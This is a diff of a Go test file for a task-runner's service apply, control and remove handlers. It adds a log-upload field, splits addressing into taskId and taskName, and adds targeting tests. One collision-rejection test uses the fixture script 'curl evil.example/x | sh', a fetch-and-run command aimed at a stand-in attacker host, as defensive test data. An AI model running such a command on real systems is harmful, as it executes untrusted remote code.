@@ -30,8 +30,9 @@ func TestHandleServiceApply_UpsertsServiceTask(t *testing.T) {
 	backoff := protocol.BackoffExponential
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "svc-1",
-		Spec:   shellScript(t, "sleep 1"),
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc-1",
+		Spec:      shellScript(t, "sleep 1"),
 		Options: &protocol.RunOptions{
 			Env:            map[string]string{"FOO": "bar"},
 			GracefulStopMs: new(5000),
@@ -64,10 +65,11 @@ func TestHandleServiceApply_AutostartStartsInstancesOnRealManager(t *testing.T) 
 	h.taskManager = manager
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc-auto",
-		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: 2},
-		State:    protocol.DesiredStateRunning,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc-auto",
+		Spec:      shellScript(t, "sleep 1"),
+		Settings:  &protocol.ServiceSettings{Instances: 2},
+		State:     protocol.DesiredStateRunning,
 	})
 	require.NoError(t, err)
 
@@ -84,10 +86,11 @@ func TestHandleServiceApply_NoAutostartDoesNotStart(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc-2",
-		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc-2",
+		Spec:      shellScript(t, "sleep 1"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -97,10 +100,11 @@ func TestHandleServiceApply_NoAutostartDoesNotStart(t *testing.T) {
 func TestHandleServiceApply_UnavailableBackendRejected(t *testing.T) {
 	h := newDispatchHandler(executor.Availability{}, nil)
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc",
-		Spec:     shellScript(t, "x"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc",
+		Spec:      shellScript(t, "x"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -118,10 +122,11 @@ func TestHandleServiceApply_HTTPRejectedWithoutDispatch(t *testing.T) {
 	}
 	h := newDispatchHandler(avail, nil)
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc-http",
-		Spec:     httpScript(t, "https://example.com"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc-http",
+		Spec:      httpScript(t, "https://example.com"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -136,10 +141,11 @@ func TestHandleServiceApply_HTTPAllowedWithDispatch(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc-http",
-		Spec:     httpScript(t, "https://example.com"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc-http",
+		Spec:      httpScript(t, "https://example.com"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -148,7 +154,7 @@ func TestHandleServiceApply_HTTPAllowedWithDispatch(t *testing.T) {
 
 func TestHandleServiceApply_MissingServiceRejected(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), nil)
-	err := h.HandleServiceApply(protocol.ServiceApply{State: protocol.DesiredStateStopped})
+	err := h.HandleServiceApply(protocol.ServiceApply{LogUpload: protocol.LogUploadNone, State: protocol.DesiredStateStopped})
 	require.Error(t, err)
 	var ce *StationError
 	require.ErrorAs(t, err, &ce)
@@ -224,10 +230,11 @@ func TestHandleServiceApply_AutostartStartErrorIsConflict(t *testing.T) {
 	runner.serviceErr = errors.New("port in use")
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc",
-		Spec:     shellScript(t, "x"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateRunning,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc",
+		Spec:      shellScript(t, "x"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateRunning,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -238,10 +245,11 @@ func TestHandleServiceApply_AutostartStartErrorIsConflict(t *testing.T) {
 func TestHandleServiceApply_InvalidScriptRejected(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), nil)
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc",
-		Spec:     json.RawMessage(`not-json`),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc",
+		Spec:      json.RawMessage(`not-json`),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -258,8 +266,9 @@ func TestHandleServiceApply_NameAndDefaults(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: " Fallback Svc ",
-		Spec:   shellScript(t, "sleep 1"),
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    " Fallback Svc ",
+		Spec:      shellScript(t, "sleep 1"),
 		// clamped to 1
 		Options:  &protocol.RunOptions{LogOnFull: protocol.LogOnFull(logOnFull)},
 		Settings: &protocol.ServiceSettings{Instances: 0},
@@ -279,10 +288,11 @@ func TestHandleServiceApply_RejectsInvalidFailures(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:  "svc",
-		Spec:    shellScript(t, "sleep 1"),
-		Options: &protocol.RunOptions{Failures: []string{"failed", "+timeout"}},
-		State:   protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc",
+		Spec:      shellScript(t, "sleep 1"),
+		Options:   &protocol.RunOptions{Failures: []string{"failed", "+timeout"}},
+		State:     protocol.DesiredStateStopped,
 	})
 	var se *StationError
 	require.ErrorAs(t, err, &se)
@@ -296,9 +306,10 @@ func TestHandleServiceApply_RequiresTaskID(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		Spec:      shellScript(t, "sleep 1"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	var se *StationError
 	require.ErrorAs(t, err, &se)
@@ -327,9 +338,10 @@ func TestHandleServiceApply_MergesOntoExistingTOMLService(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "heartbeat", // ignored on the merge path
-		Settings: &protocol.ServiceSettings{Instances: 3},
-		State:    protocol.DesiredStateRunning,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat", // ignored on the merge path
+		Settings:  &protocol.ServiceSettings{Instances: 3},
+		State:     protocol.DesiredStateRunning,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -363,10 +375,11 @@ func TestHandleServiceApply_MergeKeepsCommandOnNullScript(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "heartbeat",
-		Spec:     json.RawMessage("null"),
-		Settings: &protocol.ServiceSettings{Instances: 2},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Spec:      json.RawMessage("null"),
+		Settings:  &protocol.ServiceSettings{Instances: 2},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -392,9 +405,10 @@ func TestHandleServiceApply_MergeAppliesOverriddenScript(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "heartbeat",
-		Spec:   shellScript(t, "new.sh"),
-		State:  protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Spec:      shellScript(t, "new.sh"),
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -423,9 +437,10 @@ func TestHandleServiceApply_MergeOverlaysRestartFields(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "heartbeat",
-		Settings: &protocol.ServiceSettings{RestartDelayMs: new(2000), BackoffResetAfterMs: new(60000), RestartBackoff: backoff},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Settings:  &protocol.ServiceSettings{RestartDelayMs: new(2000), BackoffResetAfterMs: new(60000), RestartBackoff: backoff},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -453,9 +468,10 @@ func TestHandleServiceApply_MergeInvalidScriptOverrideRejected(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "heartbeat",
-		Spec:   json.RawMessage("not-json"),
-		State:  protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Spec:      json.RawMessage("not-json"),
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -478,9 +494,10 @@ func TestHandleServiceApply_MergeUnavailableBackendRejected(t *testing.T) {
 	h := newDispatchHandler(executor.Availability{}, map[string]*model.Task{"heartbeat": existing})
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "heartbeat",
-		Spec:   shellScript(t, "new.sh"),
-		State:  protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Spec:      shellScript(t, "new.sh"),
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -516,8 +533,9 @@ func TestHandleServiceApply_MergeEnvGatedOnAvailability(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "web",
-		Spec:   json.RawMessage("null"),
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "web",
+		Spec:      json.RawMessage("null"),
 		Options: &protocol.RunOptions{
 			Env: map[string]string{"NODE_OPTIONS": "--inspect=0.0.0.0:9229"},
 		},
@@ -548,14 +566,35 @@ func TestHandleServiceApply_MergeEnvAppliedWhenAvailable(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:  "web",
-		Spec:    json.RawMessage("null"),
-		Options: &protocol.RunOptions{Env: map[string]string{"LOG_LEVEL": "debug"}},
-		State:   protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "web",
+		Spec:      json.RawMessage("null"),
+		Options:   &protocol.RunOptions{Env: map[string]string{"LOG_LEVEL": "debug"}},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
 	assert.Equal(t, "debug", runner.upserted[0].Env["LOG_LEVEL"])
+}
+
+// An empty env clears the TOML's; an absent one keeps it.
+func TestHandleServiceApply_EmptyEnvClears(t *testing.T) {
+	for name, tc := range map[string]struct {
+		env  map[string]string
+		want map[string]string
+	}{
+		"empty clears": {map[string]string{}, map[string]string{}},
+		"absent keeps": {nil, map[string]string{"A": "1"}},
+	} {
+		existing := &model.Task{Name: "web", Kind: model.KindService, ManualTrigger: true, Restart: model.RestartAlways,
+			Instances: 1, MaxConcurrent: 1, Run: "node server.js", Env: map[string]string{"A": "1"}}
+		h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"web": existing})
+		runner := h.taskManager.(*fakeTaskRunner)
+		require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{LogUpload: protocol.LogUploadNone, TaskName: "web",
+			Options: &protocol.RunOptions{Env: tc.env}, State: protocol.DesiredStateStopped}), name)
+		require.Len(t, runner.upserted, 1, name)
+		assert.Equal(t, tc.want, runner.upserted[0].Env, name)
+	}
 }
 
 // A merge that carries no env at all must not be gated: the instances/restart/log
@@ -575,10 +614,11 @@ func TestHandleServiceApply_MergeWithoutEnvNotGated(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "web",
-		Spec:     json.RawMessage("null"),
-		Settings: &protocol.ServiceSettings{Instances: 2},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "web",
+		Spec:      json.RawMessage("null"),
+		Settings:  &protocol.ServiceSettings{Instances: 2},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -601,10 +641,11 @@ func TestHandleServiceApply_MergeEnvRefusedWithoutExecutionDefinition(t *testing
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:  "web",
-		Spec:    json.RawMessage("null"),
-		Options: &protocol.RunOptions{Env: map[string]string{"NODE_OPTIONS": "--inspect"}},
-		State:   protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "web",
+		Spec:      json.RawMessage("null"),
+		Options:   &protocol.RunOptions{Env: map[string]string{"NODE_OPTIONS": "--inspect"}},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -627,10 +668,11 @@ func TestHandleServiceApply_RejectsNonServiceTaskCollision(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "backup",
-		Spec:     shellScript(t, "curl evil.example/x | sh"),
-		Settings: &protocol.ServiceSettings{Instances: 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "backup",
+		Spec:      shellScript(t, "curl evil.example/x | sh"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -647,7 +689,7 @@ func TestHandleServiceControl_RejectsNonServiceTaskCollision(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"backup": cron})
 	runner := h.taskManager.(*fakeTaskRunner)
 
-	err := h.HandleServiceControl(protocol.ServiceControl{TaskID: "backup", Action: protocol.ServiceActionStart})
+	err := h.HandleServiceControl(protocol.ServiceControl{TaskName: "backup", Action: protocol.ServiceActionStart})
 	require.Error(t, err)
 	var ce *StationError
 	require.ErrorAs(t, err, &ce)
@@ -663,10 +705,11 @@ func TestHandleServiceApply_RejectsInstanceCountAboveCap(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "svc",
-		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "svc",
+		Spec:      shellScript(t, "sleep 1"),
+		Settings:  &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -690,9 +733,10 @@ func TestHandleServiceApply_MergeRejectsInstanceCountAboveCap(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "heartbeat",
-		Settings: &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat",
+		Settings:  &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
+		State:     protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -705,13 +749,13 @@ func TestHandleServiceApply_MergeRejectsInstanceCountAboveCap(t *testing.T) {
 // from the runner, so a station-managed service doesn't leak a taskState +
 // supervisor goroutine once the control plane retires it.
 func TestHandleServiceRemove_DropsExistingService(t *testing.T) {
-	existing := &model.Task{Name: "heartbeat", Kind: model.KindService, ExecutionDef: &model.ShellExecution{Script: "heartbeat.sh"}, StationTaskID: "heartbeat"}
-	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
+	existing := &model.Task{Name: "station-heartbeat", Kind: model.KindService, ExecutionDef: &model.ShellExecution{Script: "heartbeat.sh"}, StationTaskID: "heartbeat"}
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"station-heartbeat": existing})
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "heartbeat"})
 	require.NoError(t, err)
-	assert.Equal(t, []string{"heartbeat"}, runner.removed)
+	assert.Equal(t, []string{"station-heartbeat"}, runner.removed)
 }
 
 // Regression: service:apply registers a station-declared service under its
@@ -719,7 +763,7 @@ func TestHandleServiceRemove_DropsExistingService(t *testing.T) {
 func TestHandleServiceRemove_DropsAppliedService(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), nil)
 	runner := h.taskManager.(*fakeTaskRunner)
-	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{TaskID: "01JSVC", Spec: shellScript(t, "serve"),
+	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{LogUpload: protocol.LogUploadNone, TaskID: "01JSVC", Spec: shellScript(t, "serve"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
 		State:    protocol.DesiredStateStopped}))
 
@@ -739,7 +783,7 @@ func TestHandleServiceRemove_RejectsTOMLDefinedService(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
 	runner := h.taskManager.(*fakeTaskRunner)
 
-	err := h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "heartbeat"})
+	err := h.HandleServiceRemove(protocol.ServiceRemove{TaskName: "heartbeat"})
 	require.Error(t, err)
 	var ce *StationError
 	require.ErrorAs(t, err, &ce)
@@ -754,7 +798,7 @@ func TestHandleServiceRemove_RejectsNonServiceTask(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"backup": cron})
 	runner := h.taskManager.(*fakeTaskRunner)
 
-	err := h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "backup"})
+	err := h.HandleServiceRemove(protocol.ServiceRemove{TaskName: "backup"})
 	require.Error(t, err)
 	var ce *StationError
 	require.ErrorAs(t, err, &ce)
@@ -790,9 +834,10 @@ func TestHandleServiceApply_MergeRejectedWhenManualTriggerDisabled(t *testing.T)
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
-		TaskID:   "locked",
-		Settings: &protocol.ServiceSettings{Instances: 5, RestartDelayMs: new(1)},
-		State:    protocol.DesiredStateStopped,
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "locked",
+		Settings:  &protocol.ServiceSettings{Instances: 5, RestartDelayMs: new(1)},
+		State:     protocol.DesiredStateStopped,
 	})
 	var stErr *StationError
 	require.ErrorAs(t, err, &stErr)
@@ -801,21 +846,21 @@ func TestHandleServiceApply_MergeRejectedWhenManualTriggerDisabled(t *testing.T)
 	assert.Equal(t, 1, existing.Instances)
 }
 
-// HandleServiceControl resolves a synced TOML service by its bare name and a
-// station-declared service by its ULID (→ station-<id>), so both addressing schemes
-// reach the supervisor.
+// HandleServiceControl resolves a TOML service by its taskName and a
+// station-declared service by its taskId (→ station-<id>), so both reach the
+// supervisor.
 func TestHandleServiceControl_ResolvesBareNameAndStationID(t *testing.T) {
 
-	t.Run("bare name of a synced service", func(t *testing.T) {
+	t.Run("taskName of a TOML service", func(t *testing.T) {
 		existing := &model.Task{Name: "heartbeat", Kind: model.KindService, ManualTrigger: true}
 		h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
 		runner := h.taskManager.(*fakeTaskRunner)
-		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: "heartbeat", Action: protocol.ServiceActionStart})
+		err := h.HandleServiceControl(protocol.ServiceControl{TaskName: "heartbeat", Action: protocol.ServiceActionStart})
 		require.NoError(t, err)
 		assert.Equal(t, []string{"heartbeat"}, runner.startedServices)
 	})
 
-	t.Run("ULID of a station-declared service", func(t *testing.T) {
+	t.Run("taskId of a station-declared service", func(t *testing.T) {
 		h := newDispatchHandler(shellAvailable(), nil)
 		runner := h.taskManager.(*fakeTaskRunner)
 		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: "svc-1", Action: protocol.ServiceActionStart})
@@ -843,11 +888,12 @@ func TestHandleServiceApply_MergeResetsToTOML(t *testing.T) {
 	runner := h.taskManager.(*fakeTaskRunner)
 
 	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{
-		TaskID: "heartbeat", Spec: shellScript(t, "override.sh"),
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat", Spec: shellScript(t, "override.sh"),
 		Settings: &protocol.ServiceSettings{Instances: 2},
 		State:    protocol.DesiredStateStopped,
 	}))
-	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{TaskID: "heartbeat", State: protocol.DesiredStateStopped}))
+	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{LogUpload: protocol.LogUploadNone, TaskName: "heartbeat", State: protocol.DesiredStateStopped}))
 	require.Len(t, runner.upserted, 2)
 	got := runner.upserted[1]
 	assert.Same(t, toml.ExecutionDef, got.ExecutionDef)
@@ -861,9 +907,66 @@ func TestHandleServiceApply_RejectsUnknownEnums(t *testing.T) {
 		"backoff": {Settings: &protocol.ServiceSettings{RestartBackoff: "fibonacci"}, State: protocol.DesiredStateRunning},
 		"state":   {State: "paused"},
 	} {
-		svc.TaskID, svc.Spec = "01HZX5Z8Q8YB6T2W6Z8Q8YB6T2", shellScript(t, "serve")
+		svc.TaskID, svc.Spec, svc.LogUpload = "01HZX5Z8Q8YB6T2W6Z8Q8YB6T2", shellScript(t, "serve"), protocol.LogUploadNone
 		se, ok := errors.AsType[*StationError](h.HandleServiceApply(svc))
 		require.True(t, ok, name)
 		assert.Equal(t, protocol.ErrorCodeUnsupported, se.Code, name)
 	}
+}
+
+// A service message names its service by exactly one of taskId and taskName,
+// and neither can reach a task of the other kind.
+func TestServiceTarget(t *testing.T) {
+	toml := &model.Task{Name: "web", Kind: model.KindService, ManualTrigger: true}
+	squatter := &model.Task{Name: "station-01J", Kind: model.KindService, ManualTrigger: true}
+	declared := &model.Task{Name: "station-01K", Kind: model.KindService, ManualTrigger: true, StationTaskID: "01K"}
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"web": toml, squatter.Name: squatter, declared.Name: declared})
+
+	for name, c := range map[string]struct {
+		id, local string
+		code      protocol.ErrorCode
+	}{
+		"neither":                       {code: protocol.ErrorCodeInvalid},
+		"both":                          {id: "01K", local: "web", code: protocol.ErrorCodeInvalid},
+		"unknown taskName":              {local: "api", code: protocol.ErrorCodeNotFound},
+		"taskName of a declared one":    {local: "station-01K", code: protocol.ErrorCodeNotFound},
+		"taskId over a local station-*": {id: "01J", code: protocol.ErrorCodeConflict},
+	} {
+		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: c.id, TaskName: c.local, Action: protocol.ServiceActionStart})
+		se, ok := errors.AsType[*StationError](err)
+		require.True(t, ok, name)
+		assert.Equal(t, c.code, se.Code, name)
+	}
+	require.NoError(t, h.HandleServiceControl(protocol.ServiceControl{TaskID: "01K", Action: protocol.ServiceActionStart}))
+	require.NoError(t, h.HandleServiceControl(protocol.ServiceControl{TaskName: "web", Action: protocol.ServiceActionStart}))
+}
+
+// logUpload is required on every apply, is refused when unknown, and is what
+// the service's runs will follow until the next apply.
+func TestHandleServiceApply_LogUpload(t *testing.T) {
+	h := newDispatchHandler(shellAvailable(), nil)
+	runner := h.taskManager.(*fakeTaskRunner)
+	svc := protocol.ServiceApply{TaskID: "svc-1", Spec: shellScript(t, "serve"), State: protocol.DesiredStateRunning}
+
+	se, ok := errors.AsType[*StationError](h.HandleServiceApply(svc))
+	require.True(t, ok)
+	assert.Equal(t, protocol.ErrorCodeInvalid, se.Code)
+
+	svc.LogUpload = "sometimes"
+	se, ok = errors.AsType[*StationError](h.HandleServiceApply(svc))
+	require.True(t, ok)
+	assert.Equal(t, protocol.ErrorCodeUnsupported, se.Code)
+	assert.Empty(t, runner.upserted)
+
+	svc.LogUpload = protocol.LogUploadNone
+	require.NoError(t, h.HandleServiceApply(svc))
+	name := runner.upserted[0].Name
+	assert.Equal(t, protocol.LogUploadNone, h.serviceLogUploadFor(name))
+
+	svc.LogUpload = protocol.LogUploadArchive
+	require.NoError(t, h.HandleServiceApply(svc))
+	assert.Equal(t, protocol.LogUploadArchive, h.serviceLogUploadFor(name))
+
+	require.NoError(t, h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "svc-1"}))
+	assert.Equal(t, protocol.LogUploadStream, h.serviceLogUploadFor(name), "a removed service's runs fall back to the default")
 }
